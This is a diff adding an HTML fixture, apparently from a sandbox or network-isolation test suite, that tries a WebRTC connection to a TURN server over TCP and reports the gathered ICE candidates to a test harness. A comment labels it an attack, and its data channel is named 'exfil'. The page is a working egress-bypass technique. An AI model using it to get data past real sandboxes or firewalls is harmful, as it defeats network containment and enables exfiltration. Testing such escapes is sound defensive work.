@@ -1,0 +1,18 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>attack: WebRTC over TCP</title>
+<!-- ATTACK: a TURN server reached over TCP. A fix that only stops UDP leaves
+     this open. -->
+<script>
+  const canary = ((window.bridge.getArgs() || {}).args || {}).canary || {};
+  const r = { attack: 'webrtc-tcp', candidates: [] };
+  try {
+    const pc = new RTCPeerConnection({ iceServers: [{ urls: canary.turnTcp, username: 'u', credential: 'p' }] });
+    pc.onicecandidate = (e) => { if (e.candidate) r.candidates.push(e.candidate.candidate); };
+    pc.createDataChannel('exfil');
+    pc.createOffer().then((o) => pc.setLocalDescription(o)).catch((e) => { r.offerError = String(e); });
+  } catch (e) {
+    r.threw = String(e);
+  }
+  setTimeout(() => window.bridge.emit('done', r), 2500);
+</script>
